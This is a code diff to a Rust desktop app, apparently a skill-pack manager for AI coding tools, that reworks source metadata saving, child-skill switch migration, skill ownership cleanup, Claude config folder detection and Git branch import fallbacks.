@@ -60,7 +60,7 @@ use skillhub_error::SkillHubError;
 use std::collections::{hash_map::DefaultHasher, BTreeMap, BTreeSet, HashMap, HashSet};
 use std::fs;
 use std::hash::{Hash, Hasher};
-use std::io::{self, Read};
+use std::io::{self, Read, Write};
 use std::path::{Component, Path, PathBuf};
 use std::process::{Command, Stdio};
 use std::sync::{
@@ -150,7 +150,6 @@ struct LegacySnapshot {
     write_gates: Vec<WriteGateCard>,
     desktop_qa_checks: Vec<DesktopQaCheckCard>,
     usage_stats: Vec<UsageStatCard>,
-    audit_events: Vec<AuditEventCard>,
     diagnostics: DiagnosticSummary,
     index: IndexReport,
     /// v3.3: per pack x AI tool delivery state, from SQLite and the last
@@ -616,7 +615,6 @@ struct SourceCard {
 struct SourceMutationResult {
     source: SourceCard,
     snapshot: Option<LegacySnapshot>,
-    delivery_reconciled: bool,
 }
 
 struct CommittedSourceMetadata {
@@ -1113,6 +1111,9 @@ struct SourceImportPromotionCard {
     security_status: String,
     security_scanned_files: usize,
     security_findings: Vec<SourceSecurityFinding>,
+    /// Kept beside the findings so that the first look at the installed files finds the same report.
+    #[serde(skip)]
+    security_unscanned: Vec<security_scan::UnscannedExecutable>,
     security_review_confirmed: bool,
 }
 
@@ -1141,14 +1142,9 @@ struct UsageStatCard {
     last_used_at: String,
 }
 
-#[derive(Serialize, Clone)]
-#[serde(rename_all = "camelCase")]
+#[cfg(test)]
 struct AuditEventCard {
-    id: String,
     event_type: String,
-    summary: String,
-    detail_json: String,
-    created_at: String,
 }
 
 #[derive(Serialize)]
@@ -1297,11 +1293,10 @@ async fn save_source_metadata(
     source_type: String,
     category: String,
     note: String,
-    enabled: bool,
     tags: Vec<String>,
 ) -> Result<SourceMutationResult, SkillHubError> {
     run_skillhub_task(move || {
-        save_source_metadata_blocking(source_id, name, source_type, category, note, enabled, tags)
+        save_source_metadata_blocking(source_id, name, source_type, category, note, tags)
     })
     .await
 }
@@ -1519,7 +1514,7 @@ fn acquire_background_write_guard_waiting(
     }
 }
 
-/// User-initiated saves (metadata, tags, version pin, delete …). Since v3.3 a
+/// User-initiated work (saves, rescan, merge duplicates, delete …). Since v3.3 a
 /// background delivery job may hold the guard after any toggle, so these wait
 /// for it (bounded) instead of failing with "busy". Every caller runs on a
 /// blocking worker, never on the window thread.
@@ -1557,6 +1552,7 @@ fn acquire_background_write_guard(operation: &str) -> Result<BackgroundWriteGuar
     };
     set_background_write_holder(operation);
     prepare_user_data(&root)?;
+    recover_interrupted_swaps(&root)?;
     Ok(guard)
 }
 
@@ -1575,7 +1571,7 @@ fn try_acquire_background_write_guard<'a>(
 }
 
 fn scan_legacy_snapshot_blocking() -> Result<LegacySnapshot, String> {
-    let _write_guard = acquire_background_write_guard("本地索引刷新")?;
+    let _write_guard = acquire_user_write_guard("本地索引刷新")?;
     scan_legacy_snapshot_under_write_guard()
 }
 
@@ -1713,7 +1709,6 @@ fn scan_index_under_write_guard(rehydrate: bool) -> Result<LegacySnapshot, Strin
         write_gates: Vec::new(),
         desktop_qa_checks: Vec::new(),
         usage_stats: Vec::new(),
-        audit_events: Vec::new(),
         diagnostics,
         index: IndexReport {
             persisted: false,
@@ -1810,7 +1805,6 @@ fn scan_index_under_write_guard(rehydrate: bool) -> Result<LegacySnapshot, Strin
             read_indexed_preset_distributions(&connection).unwrap_or_default();
         snapshot.operation_runners =
             read_indexed_operation_runners(&connection, &root).unwrap_or_default();
-        snapshot.audit_events = read_indexed_audit_events(&connection).unwrap_or_default();
     }
     snapshot.write_gates = derive_write_gates(
         &snapshot.diagnostics,
@@ -2658,7 +2652,7 @@ fn rollback_source_to_latest_backup_blocking(source_id: String) -> Result<Legacy
 }
 
 fn refresh_agent_detection_blocking() -> Result<LegacySnapshot, String> {
-    let _write_guard = acquire_background_write_guard("AI 工具检测刷新")?;
+    let _write_guard = acquire_user_write_guard("AI 工具检测刷新")?;
     let root = resolve_legacy_root()?;
 
     run_diagnostics_export_script(&root)?;
@@ -3000,6 +2994,7 @@ fn read_back_delivery_targets(
 
 /// One-time v3.3 migration (§2.3). Idempotent; run under the write guard.
 fn ensure_v33_delivery_migration(root: &Path, connection: &mut Connection) -> Result<(), String> {
+    settle_child_switches_once(root, connection)?;
     if skill_delivery::read_pref(connection, skill_delivery::PREF_MIGRATION)?
         .is_some_and(|value| value.starts_with("done:"))
     {
@@ -3013,6 +3008,60 @@ fn ensure_v33_delivery_migration(root: &Path, connection: &mut Connection) -> Re
     Ok(())
 }
 
+/// Up to 3.3.3 switching a child off did nothing when its pack keeps the skill in more than
+/// one folder: another copy stayed in the parent. The switch now covers every copy, so one
+/// that had no effect goes back on. Updating the app never takes a working skill away.
+fn settle_child_switches_once(root: &Path, connection: &Connection) -> Result<(), String> {
+    const SETTLED: &str = "child_switches_cover_copies";
+    if skill_delivery::read_pref(connection, SETTLED)?.is_some() {
+        return Ok(());
+    }
+    let mut statement = connection
+        .prepare(
+            "SELECT k.id, k.name, s.name, COALESCE(s.local_path, ''), k.relative_path
+             FROM skill_overrides ko
+             JOIN skills k ON k.id = ko.skill_id
+             JOIN sources s ON s.id = k.source_id
+             WHERE ko.enabled = 0",
+        )
+        .map_err(|error| format!("Cannot prepare child switches: {error}"))?;
+    let switched_off = statement
+        .query_map([], |row| {
+            Ok((
+                row.get::<_, String>(0)?,
+                row.get::<_, String>(1)?,
+                row.get::<_, String>(2)?,
+                row.get::<_, String>(3)?,
+                row.get::<_, String>(4)?,
+            ))
+        })
+        .map_err(|error| format!("Cannot read child switches: {error}"))?
+        .collect::<Result<Vec<_>, _>>()
+        .map_err(|error| format!("Cannot decode child switches: {error}"))?;
+    for (skill_id, skill, pack, pack_path, relative) in switched_off {
+        let parent = managed_sources_dir(root)
+            .join(ROUTER_HUB_FOLDER)
+            .join(pack_entry_name(&pack_path, &pack))
+            .join("SKILL.md");
+        // A parent that still lists the switched-off file itself is only out of date, as while
+        // syncing is paused.
+        let own = relative.replace('\\', "/");
+        let own = format!("{}/SKILL.md`", own.trim_start_matches("github_sources"));
+        let still_callable = fs::read_to_string(parent).is_ok_and(|text| {
+            text.contains(&format!("{CHILD_SKILL_MARKER} `${skill}`")) && !text.contains(&own)
+        });
+        if still_callable {
+            connection
+                .execute(
+                    "UPDATE skill_overrides SET enabled = NULL WHERE skill_id = ?1",
+                    params![skill_id],
+                )
+                .map_err(|error| format!("Cannot settle child switch: {error}"))?;
+        }
+    }
+    skill_delivery::write_pref(connection, SETTLED, "done")
+}
+
 fn disabled_child_skills_file(root: &Path) -> PathBuf {
     private_state_dir(root).join("disabled-child-skills.json")
 }
@@ -3024,24 +3073,32 @@ fn disabled_child_skills_file(root: &Path) -> PathBuf {
 fn write_disabled_child_skills(root: &Path, connection: &Connection) -> Result<(), String> {
     let mut statement = connection
         .prepare(
-            "SELECT k.relative_path FROM skills k
+            "SELECT k.relative_path, k.name FROM skills k
              JOIN sources s ON s.id = k.source_id
              LEFT JOIN skill_overrides ko ON ko.skill_id = k.id
              WHERE COALESCE(ko.enabled, k.enabled, 1) = 0",
         )
         .map_err(|error| format!("Cannot prepare disabled child query: {error}"))?;
-    let relative_paths = statement
-        .query_map([], |row| row.get::<_, String>(0))
+    let switched_off = statement
+        .query_map([], |row| {
+            Ok((row.get::<_, String>(0)?, row.get::<_, String>(1)?))
+        })
         .map_err(|error| format!("Cannot read disabled children: {error}"))?
         .collect::<Result<Vec<_>, _>>()
         .map_err(|error| format!("Cannot decode disabled children: {error}"))?;
     let sources_dir = managed_sources_dir(root);
     let mut paths = BTreeSet::new();
-    for relative in relative_paths {
+    let mut names = BTreeSet::new();
+    for (relative, name) in switched_off {
         let normalized = relative.replace('/', "\\");
         let Some(rest) = normalized.strip_prefix("github_sources\\") else {
             continue;
         };
+        // By name as well: an update may have dropped the very copy the switch was set on.
+        names.insert(source_skill_identity_key(
+            rest.split('\\').next().unwrap_or_default(),
+            &name,
+        ));
         let manifest = sources_dir.join(rest).join("SKILL.md");
         paths.insert(normalize_router_child_path(
             &manifest.to_string_lossy().replace('\\', "/"),
@@ -3058,6 +3115,7 @@ fn write_disabled_child_skills(root: &Path, connection: &Connection) -> Result<(
     let body = serde_json::to_string_pretty(&serde_json::json!({
         "version": 1,
         "skillFiles": paths,
+        "skillNames": names,
     }))
     .map_err(|error| format!("Cannot serialize disabled children: {error}"))?;
     fs::write(&path, format!("{body}\n"))
@@ -3072,17 +3130,21 @@ fn normalize_router_child_path(value: &str) -> String {
 }
 
 fn read_disabled_child_skills(root: &Path) -> HashSet<String> {
-    read_json(&disabled_child_skills_file(root))
-        .and_then(|value| value.get("skillFiles").cloned())
-        .and_then(|value| value.as_array().cloned())
-        .map(|items| {
-            items
-                .iter()
-                .filter_map(Value::as_str)
-                .map(normalize_router_child_path)
-                .collect()
-        })
-        .unwrap_or_default()
+    let list = read_json(&disabled_child_skills_file(root)).unwrap_or_default();
+    let items = |key: &str| {
+        list.get(key)
+            .and_then(Value::as_array)
+            .into_iter()
+            .flatten()
+            .filter_map(Value::as_str)
+            .map(str::to_string)
+            .collect::<Vec<_>>()
+    };
+    items("skillFiles")
+        .iter()
+        .map(|path| normalize_router_child_path(path))
+        .chain(items("skillNames"))
+        .collect()
 }
 
 /// The full sync's script run: Git sources are fetched, not pulled, and the
@@ -4101,8 +4163,8 @@ fn directory_has_name_prefix(directory: &Path, prefixes: &[&str]) -> bool {
     })
 }
 
-fn claude_desktop_code_executable(roaming_root: &Path) -> Option<PathBuf> {
-    let runtime_root = roaming_root.join("Claude").join("claude-code");
+fn claude_desktop_code_executable(claude_data: &Path) -> Option<PathBuf> {
+    let runtime_root = claude_data.join("claude-code");
     for version in fs::read_dir(runtime_root).ok()?.take(128).flatten() {
         let name = version.file_name().to_string_lossy().into_owned();
         if !name.split('.').take(3).all(|part| {
@@ -4132,12 +4194,24 @@ fn claude_desktop_code_executable(roaming_root: &Path) -> Option<PathBuf> {
     None
 }
 
+/// Claude Desktop's data folder: where it is today, then where older versions kept it.
 fn claude_desktop_code_installation(roaming_root: &Path, local_root: &Path) -> Option<PathBuf> {
-    claude_desktop_code_executable(roaming_root).or_else(|| {
-        claude_desktop_code_executable(
-            &local_root.join("Packages/Claude_pzs8sxrjxfjjc/LocalCache/Roaming"),
-        )
-    })
+    [
+        local_root.join("Claude-Data/claude_pzs8sxrjxfjjc"),
+        roaming_root.join("Claude"),
+        local_root.join("Packages/Claude_pzs8sxrjxfjjc/LocalCache/Roaming/Claude"),
+    ]
+    .iter()
+    .find_map(|folder| claude_desktop_code_executable(folder))
+}
+
+/// Where Claude Code keeps its settings and skills: `CLAUDE_CONFIG_DIR`, else `~/.claude`.
+pub(crate) fn claude_config_root(home: &Path) -> PathBuf {
+    std::env::var("CLAUDE_CONFIG_DIR")
+        .ok()
+        .filter(|value| !value.trim().is_empty())
+        .map(|value| expand_delivery_environment_path(&value))
+        .unwrap_or_else(|| home.join(".claude"))
 }
 
 fn delivery_recipient_states(
@@ -4148,11 +4222,7 @@ fn delivery_recipient_states(
         return Ok(Vec::new());
     }
 
-    let claude_root = std::env::var("CLAUDE_CONFIG_DIR")
-        .ok()
-        .filter(|value| !value.trim().is_empty())
-        .map(|value| expand_delivery_environment_path(&value))
-        .unwrap_or_else(|| home.join(".claude"));
+    let claude_root = claude_config_root(&home);
     let claude_target = claude_root.join("skills");
     let roaming_root = std::env::var_os("APPDATA")
         .map(PathBuf::from)
@@ -5158,6 +5228,8 @@ fn command_output_with_timeout(
     command_output_with_timeout_and_cancel(command, timeout, timeout_message, None)
 }
 
+const COMMAND_NOT_STARTED: &str = "无法启动后台命令：";
+
 fn command_output_with_timeout_and_cancel(
     command: &mut Command,
     timeout: Duration,
@@ -5198,7 +5270,7 @@ fn command_output_with_input_timeout_and_cancel(
     }
     let mut child = command
         .spawn()
-        .map_err(|error| format!("无法启动后台命令：{error}"))?;
+        .map_err(|error| format!("{COMMAND_NOT_STARTED}{error}"))?;
     let stdin_writer = match (input, child.stdin.take()) {
         (Some(bytes), Some(mut stream)) => Some(thread::spawn(move || {
             use std::io::Write;
@@ -5671,93 +5743,47 @@ fn save_source_metadata_blocking(
     source_type: String,
     category: String,
     note: String,
-    enabled: bool,
     tags: Vec<String>,
 ) -> Result<SourceMutationResult, SkillHubError> {
     let _write_guard = acquire_user_write_guard("来源保存")?;
     let root = resolve_legacy_root()?;
     let mut connection = open_index_database(&root)?;
-    // I-5: turning a flagged pack on needs the explicit review dialog
-    // (`set_source_library_enabled` with `securityReviewConfirmed`).
-    let previously_enabled = read_indexed_sources(&connection)?
-        .iter()
-        .find(|source| source.id == source_id)
-        .map(|source| source.enabled);
-    if enabled && previously_enabled == Some(false) {
-        check_security_review(&connection, &source_id, false)?;
-    }
-    // Delivery happens in the queue (I-4), never inside this save.
-    let committed = save_source_metadata_and_tags_with_delivery(
+    let committed = save_source_metadata_and_tags_in_connection(
         &mut connection,
         &source_id,
         &name,
         &source_type,
         &category,
         &note,
-        enabled,
         &tags,
-        |_| Ok(()),
     )?;
-    let delivery_changed = committed.previous.enabled != committed.source.enabled;
-    if delivery_changed {
-        if enabled {
-            skill_delivery::materialize_defaults(&connection)?;
-        }
-        delivery_queue::request(delivery_queue::Depth::Full, "library", false);
-    }
-    let structural_snapshot_required = delivery_changed
-        || committed.previous.name != committed.source.name
+    let snapshot_required = committed.previous.name != committed.source.name
         || committed.previous.source_type != committed.source.source_type
         || committed.previous.category_id != committed.source.category_id;
-    let source = committed.source;
     Ok(source_mutation_result_after_commit(
-        source,
-        false,
-        structural_snapshot_required,
+        committed.source,
+        snapshot_required,
         load_indexed_snapshot_under_write_guard,
-    )?)
+    ))
 }
 
 fn source_mutation_result_after_commit<F>(
     source: SourceCard,
-    delivery_reconciled: bool,
     snapshot_required: bool,
     load_snapshot: F,
-) -> Result<SourceMutationResult, String>
+) -> SourceMutationResult
 where
     F: FnOnce() -> Result<LegacySnapshot, String>,
 {
-    let snapshot = if snapshot_required {
-        match load_snapshot() {
-            Ok(snapshot) if snapshot.sources.iter().any(|item| item.id == source.id) => {
-                Some(snapshot)
-            }
-            Ok(_) if delivery_reconciled => {
-                return Err(
-                    "来源信息已保存，但 AI 工具 Skill 交付后的索引缺少该来源；请点击同步重试。"
-                        .to_string(),
-                );
-            }
-            Err(error) if delivery_reconciled => {
-                return Err(format!(
-                    "来源信息已保存，但 AI 工具 Skill 交付核对失败：{}；请点击同步重试。",
-                    error
-                ));
-            }
-            _ => None,
-        }
-    } else {
-        None
-    };
-    Ok(SourceMutationResult {
-        source,
-        snapshot,
-        delivery_reconciled,
-    })
+    let snapshot = snapshot_required
+        .then(load_snapshot)
+        .and_then(Result::ok)
+        .filter(|snapshot| snapshot.sources.iter().any(|item| item.id == source.id));
+    SourceMutationResult { source, snapshot }
 }
 
-#[allow(clippy::too_many_arguments)]
-#[cfg(test)]
+/// Name, type, category, note and tags in one go. The library switch is not one of them: a
+/// window that was open before the pack was switched off would turn it on again.
 fn save_source_metadata_and_tags_in_connection(
     connection: &mut Connection,
     source_id: &str,
@@ -5765,42 +5791,15 @@ fn save_source_metadata_and_tags_in_connection(
     source_type: &str,
     category: &str,
     note: &str,
-    enabled: bool,
     tags: &[String],
-) -> Result<bool, String> {
-    save_source_metadata_and_tags_with_delivery(
-        connection,
-        source_id,
-        name,
-        source_type,
-        category,
-        note,
-        enabled,
-        tags,
-        |_| Ok(()),
-    )
-    .map(|committed| committed.previous.enabled)
-}
-
-#[allow(clippy::too_many_arguments)]
-fn save_source_metadata_and_tags_with_delivery<F>(
-    connection: &mut Connection,
-    source_id: &str,
-    name: &str,
-    source_type: &str,
-    category: &str,
-    note: &str,
-    enabled: bool,
-    tags: &[String],
-    mut reconcile_delivery: F,
-) -> Result<CommittedSourceMetadata, String>
-where
-    F: FnMut(&Connection) -> Result<(), String>,
-{
-    let previous = read_indexed_sources(connection)?
-        .into_iter()
-        .find(|source| source.id == source_id)
-        .ok_or_else(|| format!("Cannot find indexed source {}.", source_id))?;
+) -> Result<CommittedSourceMetadata, String> {
+    let find = |connection: &Connection| {
+        read_indexed_sources(connection)?
+            .into_iter()
+            .find(|source| source.id == source_id)
+            .ok_or_else(|| format!("Cannot find indexed source {}.", source_id))
+    };
+    let previous = find(connection)?;
     let transaction = connection
         .transaction()
         .map_err(|error| format!("Cannot start source metadata transaction: {}", error))?;
@@ -5811,49 +5810,13 @@ where
         source_type,
         category,
         note,
-        enabled,
+        None,
     )?;
     set_source_tags_in_connection(&transaction, source_id, tags)?;
-    let source = read_indexed_sources(&transaction)?
-        .into_iter()
-        .find(|source| source.id == source_id)
-        .ok_or_else(|| format!("Cannot find saved source {}.", source_id))?;
-
-    if previous.enabled == enabled {
-        transaction
-            .commit()
-            .map_err(|error| format!("Cannot commit source metadata transaction: {}", error))?;
-        return Ok(CommittedSourceMetadata { previous, source });
-    }
-
-    if let Err(delivery_error) = reconcile_delivery(&transaction) {
-        transaction
-            .rollback()
-            .map_err(|rollback_error| {
-                format!(
-                    "Agent Skill delivery failed ({delivery_error}); source metadata rollback also failed: {rollback_error}"
-                )
-            })?;
-        return match reconcile_delivery(connection) {
-            Ok(()) => Err(format!(
-                "Agent Skill delivery failed ({delivery_error}); source metadata was rolled back and the previous delivery state was restored."
-            )),
-            Err(compensation_error) => Err(format!(
-                "Agent Skill delivery failed ({delivery_error}); source metadata was rolled back, but restoring the previous delivery state also failed ({compensation_error})."
-            )),
-        };
-    }
-
-    if let Err(commit_error) = transaction.commit() {
-        return match reconcile_delivery(connection) {
-            Ok(()) => Err(format!(
-                "Agent Skill delivery completed, but source metadata commit failed ({commit_error}); the previous delivery state was restored."
-            )),
-            Err(compensation_error) => Err(format!(
-                "Agent Skill delivery completed, but source metadata commit failed ({commit_error}); restoring the previous delivery state also failed ({compensation_error})."
-            )),
-        };
-    }
+    let source = find(&transaction)?;
+    transaction
+        .commit()
+        .map_err(|error| format!("Cannot commit source metadata transaction: {}", error))?;
     Ok(CommittedSourceMetadata { previous, source })
 }
 
@@ -5906,7 +5869,7 @@ async fn apply_source_identity_migration(
     source_ids: Vec<String>,
 ) -> Result<LegacySnapshot, String> {
     run_blocking_task(move || {
-        let _guard = acquire_background_write_guard("统一来源命名")?;
+        let _guard = acquire_user_write_guard("统一来源命名")?;
         let root = resolve_legacy_root()?;
         let mut connection = open_index_database(&root)?;
         let journal = identity_migration::apply(&root, &mut connection, &source_ids)?;
@@ -5987,9 +5950,9 @@ fn repository_content_is_contained(
 }
 
 fn consolidate_duplicate_sources_blocking() -> Result<LegacySnapshot, String> {
-    let _guard = acquire_background_write_guard("合并重复来源")?;
+    let _guard = acquire_user_write_guard("合并重复来源")?;
     let root = resolve_legacy_root()?;
-    let mut connection = open_index_database(&root)?;
+    let connection = open_index_database(&root)?;
     let mut groups: BTreeMap<String, Vec<SourceCard>> = BTreeMap::new();
     let mut sources = read_indexed_sources(&connection)?;
     hydrate_source_urls_from_git(&root, &mut sources);
@@ -6118,13 +6081,10 @@ fn consolidate_duplicate_sources_blocking() -> Result<LegacySnapshot, String> {
         None
     };
     let mut moved: Vec<(PathBuf, PathBuf)> = Vec::new();
-    let operation = (|| -> Result<(), String> {
+    let operation = source_governance::atomically(&connection, || {
         for (primary, duplicate, path) in pairs {
-            let report = source_identity::merge_source_metadata(
-                &mut connection,
-                &primary.id,
-                &duplicate.id,
-            )?;
+            let report =
+                source_identity::merge_source_metadata(&connection, &primary.id, &duplicate.id)?;
             let destination = backup.join(path.file_name().ok_or("来源路径无效")?);
             let manifest = serde_json::json!({"report":report,"originalPath":path,"backupPath":destination,"databaseBackup":backup.join("before.sqlite3")});
             fs::write(
@@ -6148,7 +6108,7 @@ fn consolidate_duplicate_sources_blocking() -> Result<LegacySnapshot, String> {
             replace_file_atomically(&config_path, bytes)?;
         }
         Ok(())
-    })();
+    });
     if let Err(error) = operation {
         if let Some(bytes) = &original_config {
             let _ = replace_file_atomically(&config_path, bytes);
@@ -6215,6 +6175,7 @@ fn delete_managed_source_blocking(source_id: String) -> Result<LegacySnapshot, S
         })
         .collect::<Vec<_>>();
     let config_plan = prepare_runtime_config_source_removal(&root, &source, &other_folders)?;
+    let skill_ids = child_skill_ids(&connection, &source.id)?;
     let mut backup_path: Option<PathBuf> = None;
     let removed_folder = if source_path.exists() {
         let destination = deleted_source_backup_path(&root, &source)?;
@@ -6262,11 +6223,12 @@ fn delete_managed_source_blocking(source_id: String) -> Result<LegacySnapshot, S
     // inherit a deleted source's rating, pin or governance state. The active
     // catalog is already healthy, so an audit-write failure must not falsely
     // tell the user that the recoverable deletion failed.
-    let cleanup_warning = cleanup_deleted_source_sqlite_state(&post_delete_connection, &source.id)
-        .and_then(|_| {
-            source_governance::remove_source_state(&root, &post_delete_connection, &source.id)
-        })
-        .err();
+    let cleanup_warning =
+        cleanup_deleted_source_sqlite_state(&post_delete_connection, &source.id, &skill_ids)
+            .and_then(|_| {
+                source_governance::remove_source_state(&root, &post_delete_connection, &source.id)
+            })
+            .err();
     let _ = write_audit_event(
         &post_delete_connection,
         "source_deleted",
@@ -7475,7 +7437,7 @@ async fn promote_staged_source_import(
                     &source.source_type,
                     &source.category_id,
                     &source.note,
-                    false,
+                    Some(false),
                 )?;
                 promotion.summary = format!(
                     "{} 已刷新本地索引并强制保持停用；未同步到 Codex、Claude 或其它 AI 工具。",
@@ -7602,7 +7564,7 @@ fn refresh_source_popularity_blocking() -> Result<SourcePopularityRefreshResult,
         (source, owner, repo, answer)
     });
 
-    let _write_guard = acquire_background_write_guard("来源热度刷新")?;
+    let _write_guard = acquire_user_write_guard("来源热度刷新")?;
     for (source, owner, repo, answer) in answers {
         match answer {
             Ok(popularity) => {
@@ -8331,6 +8293,10 @@ fn ensure_runtime_schema(connection: &Connection) -> Result<(), String> {
             );
             CREATE UNIQUE INDEX IF NOT EXISTS idx_skill_folders_name_nocase
                 ON skill_folders(name COLLATE NOCASE);
+            CREATE TABLE IF NOT EXISTS skill_owners (
+                skill_id TEXT PRIMARY KEY,
+                source_id TEXT NOT NULL
+            );
             CREATE TABLE IF NOT EXISTS skill_folder_memberships (
                 skill_id TEXT PRIMARY KEY,
                 folder_id TEXT NOT NULL,
@@ -8585,7 +8551,6 @@ fn read_snapshot_from_database_with_runtime(
     } else {
         Vec::new()
     };
-    let audit_events = read_indexed_audit_events(connection)?;
     let diagnostics = read_indexed_diagnostics(connection);
     let index = read_index_report(
         connection,
@@ -8684,7 +8649,6 @@ fn read_snapshot_from_database_with_runtime(
         write_gates,
         desktop_qa_checks,
         usage_stats,
-        audit_events,
         diagnostics,
         index,
     })
@@ -8866,7 +8830,8 @@ fn set_source_metadata_override_in_connection(
     source_type: &str,
     category: &str,
     note: &str,
-    enabled: bool,
+    // `None` leaves the switch as it is.
+    enabled: Option<bool>,
 ) -> Result<(), String> {
     let source_id = compact_note(source_id);
     let display_name = compact_note(name);
@@ -8913,7 +8878,7 @@ fn set_source_metadata_override_in_connection(
                 source_type = excluded.source_type,
                 category_id = excluded.category_id,
                 note = excluded.note,
-                enabled = excluded.enabled,
+                enabled = COALESCE(excluded.enabled, source_overrides.enabled),
                 updated_at = excluded.updated_at",
             params![
                 &source_id,
@@ -8921,7 +8886,7 @@ fn set_source_metadata_override_in_connection(
                 &source_type,
                 &category,
                 &note,
-                if enabled { 1 } else { 0 },
+                enabled.map(i64::from),
                 &timestamp
             ],
         )
@@ -8990,7 +8955,6 @@ fn set_sources_bulk_metadata_in_connection(
         } else {
             category.as_str()
         };
-        let next_enabled = enabled.unwrap_or(source.enabled);
         set_source_metadata_override_in_connection(
             connection,
             &source.id,
@@ -8998,7 +8962,7 @@ fn set_sources_bulk_metadata_in_connection(
             &source.source_type,
             next_category,
             &source.note,
-            next_enabled,
+            enabled,
         )?;
         updated += 1;
         updated_ids.push(source_id);
@@ -11046,6 +11010,7 @@ fn persist_snapshot(root: &Path, snapshot: &LegacySnapshot) -> Result<IndexRepor
         )
         .map_err(|error| format!("Cannot write v2 audit event: {}", error))?;
 
+    settle_skill_owners(&transaction)?;
     transaction
         .commit()
         .map_err(|error| format!("Cannot commit v2 SQLite index: {}", error))?;
@@ -11306,7 +11271,7 @@ fn read_indexed_sources(connection: &Connection) -> Result<Vec<SourceCard>, Stri
             LEFT JOIN source_folder_memberships ON source_folder_memberships.source_id = sources.id
             LEFT JOIN skill_folders ON skill_folders.id = source_folder_memberships.folder_id
             GROUP BY sources.id
-            ORDER BY lower(display_name)",
+            ORDER BY lower(COALESCE(NULLIF(source_overrides.display_name, ''), sources.name))",
         )
         .map_err(|error| format!("Cannot prepare indexed source query: {}", error))?;
 
@@ -11365,10 +11330,11 @@ fn read_indexed_skills(connection: &Connection) -> Result<Vec<SkillCard>, String
                 COALESCE(skills.is_router_hub, 0) AS is_router_hub,
                 skills.usage_guide,
                 CASE
+                    WHEN COALESCE(skill_overrides.description, '') <> ''
+                    THEN 'manual+description+' || skills.metadata_origin
                     WHEN skill_overrides.skill_id IS NOT NULL AND (
                         skill_overrides.display_name <> ''
                         OR skill_overrides.category_id <> ''
-                        OR skill_overrides.description <> ''
                         OR skill_overrides.note <> ''
                     )
                     THEN 'manual+' || skills.metadata_origin
@@ -12184,11 +12150,76 @@ fn runtime_config_repo_matches_source(
     false
 }
 
+/// What a person set for one skill: its name, switch and rating, its tags, its folder.
+const SKILL_STATE_TABLES: [&str; 3] = [
+    "skill_overrides",
+    "skill_tag_overrides",
+    "skill_folder_memberships",
+];
+
+/// A name one pack gave up can go to a skill of another pack, which must start with its own
+/// switch and rating. A pack that is gone altogether was merged or moved: its skills keep theirs.
+fn settle_skill_owners(connection: &Connection) -> Result<(), String> {
+    for table in SKILL_STATE_TABLES {
+        connection
+            .execute(
+                &format!(
+                    "DELETE FROM {table} WHERE skill_id IN (
+                        SELECT k.id FROM skills k JOIN skill_owners o ON o.skill_id = k.id
+                        WHERE o.source_id != k.source_id
+                          AND o.source_id IN (SELECT id FROM sources))"
+                ),
+                [],
+            )
+            .map_err(|error| format!("Cannot settle {table}: {error}"))?;
+    }
+    connection
+        .execute(
+            "INSERT OR REPLACE INTO skill_owners
+             SELECT id, source_id FROM skills WHERE source_id IS NOT NULL",
+            [],
+        )
+        .map_err(|error| format!("Cannot record skill owners: {error}"))?;
+    Ok(())
+}
+
+/// The children a source has, and those an update took away.
+fn child_skill_ids(connection: &Connection, source_id: &str) -> Result<Vec<String>, String> {
+    connection
+        .prepare(
+            "SELECT id FROM skills WHERE source_id = ?1
+             UNION SELECT skill_id FROM skill_owners WHERE source_id = ?1",
+        )
+        .and_then(|mut statement| {
+            statement
+                .query_map([source_id], |row| row.get(0))?
+                .collect()
+        })
+        .map_err(|error| format!("Cannot read the Skills of source {source_id}: {error}"))
+}
+
+/// `skill_ids` are the children it had. Their names are free again, and the next pack with
+/// the same child name must start with its own switch and rating.
 fn cleanup_deleted_source_sqlite_state(
     connection: &Connection,
     source_id: &str,
+    skill_ids: &[String],
 ) -> Result<(), String> {
+    for table in SKILL_STATE_TABLES {
+        for skill_id in skill_ids {
+            connection
+                .execute(
+                    &format!(
+                        "DELETE FROM {table}
+                         WHERE skill_id = ?1 AND skill_id NOT IN (SELECT id FROM skills)"
+                    ),
+                    [skill_id],
+                )
+                .map_err(|error| format!("Cannot clean deleted Skills from {table}: {error}"))?;
+        }
+    }
     for (table, column) in [
+        ("skill_owners", "source_id"),
         ("source_overrides", "source_id"),
         ("source_tag_overrides", "source_id"),
         ("source_tags", "source_id"),
@@ -12730,6 +12761,14 @@ fn stage_github_source_import_with_git_program_and_control(
     if let Some(git_failure) = git_failure {
         #[cfg(test)]
         eprintln!("Git import fallback reason: {git_failure}");
+        // The branch or tag that was asked for is not there, and nothing below may bring
+        // another one instead.
+        // (Git cannot clone a commit by its number; the archive below can.)
+        let wanted = import_scope().0;
+        let commit = wanted.len() == 40 && wanted.bytes().all(|byte| byte.is_ascii_hexdigit());
+        if !commit && git_failure.contains("Remote branch") && git_failure.contains("not found") {
+            return Err(git_failure);
+        }
         control.emit(
             "git",
             "fallback",
@@ -13280,11 +13319,13 @@ fn stage_github_source_import_via_api(
     let agent = github_http_agent();
     let repo_url = format!("https://api.github.com/repos/{}/{}", owner, repo);
     let repo_payload = github_json_request(&agent, &repo_url, &owner, &repo)?;
+    let wanted = import_scope().0;
     let default_branch = repo_payload
         .get("default_branch")
         .and_then(Value::as_str)
+        .filter(|_| wanted.is_empty())
         .filter(|value| !value.trim().is_empty())
-        .unwrap_or("main")
+        .unwrap_or(if wanted.is_empty() { "main" } else { &wanted })
         .to_string();
     let tree_url = format!(
         "https://api.github.com/repos/{}/{}/git/trees/{}?recursive=1",
@@ -13424,7 +13465,9 @@ fn ensure_github_api_file_fallback_allowed(has_token: bool) -> Result<(), String
 
 fn friendly_git_import_failure(raw: &str) -> String {
     let normalized = raw.to_ascii_lowercase();
-    if normalized.contains("filename too long")
+    if raw.starts_with(COMMAND_NOT_STARTED) {
+        "系统 Git 不可用；已自动尝试内置 ZIP 下载。".to_string()
+    } else if normalized.contains("filename too long")
         || normalized.contains("the filename or extension is too long")
     {
         "Git 已连接仓库，但 Windows 长路径检出失败；AI SkillHub 将启用 Git longpaths 后重试。"
@@ -13468,6 +13511,9 @@ fn stage_github_source_import_via_release_asset_with_control(
     control: &SourceImportControl,
 ) -> Result<GithubCodeloadResult, String> {
     control.ensure_active()?;
+    if !import_scope().0.is_empty() {
+        return Err("指定了分支或标签，没有改用最新的 Release。".to_string());
+    }
     let (owner, repo) = parse_github_repo(&plan.normalized_target)
         .ok_or_else(|| "GitHub 地址无法解析。".to_string())?;
     control.emit(
@@ -14588,6 +14634,93 @@ fn discard_retained_snapshot(
     }
 }
 
